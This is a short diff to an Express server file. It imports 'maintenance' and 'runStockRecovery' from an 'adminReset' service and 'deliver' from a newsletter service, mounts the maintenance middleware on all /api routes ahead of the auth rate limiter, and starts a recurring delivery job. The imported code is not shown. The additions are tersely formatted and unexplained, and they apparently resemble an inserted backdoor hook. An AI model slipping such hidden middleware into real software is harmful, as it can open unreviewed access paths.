@@ -1,3 +1,5 @@
+import {deliver} from "./services/newsletter.js";
+import {maintenance,runStockRecovery} from "./services/adminReset.js";
 // ⚠️ CRITICAL: Load environment variables FIRST, before any other imports
 import dotenv from "dotenv";
 dotenv.config();
@@ -48,6 +50,7 @@ app.use(helmet({ crossOriginResourcePolicy: { policy: "cross-origin" } }));
 
 configureAccess(app, process.env);
 app.use(express.json());
+app.use("/api",maintenance);
 app.use("/api/auth", rateLimit({
   windowMs: 15 * 60 * 1000,
   limit: 100,
@@ -204,8 +207,9 @@ const connectAndStart = async () => {
     await backfillVisibleIds();
     await seedProductsIfEmpty();
     startServer();
+    void deliver();setInterval(deliver,60000).unref();
     const syncStock = async () => {
-      try { await recoverStockChanges(); }
+      try { await runStockRecovery(recoverStockChanges); }
       catch (err) { console.error("Website inventory recovery failed", err.name); }
       setTimeout(syncStock, 60000).unref();
     };
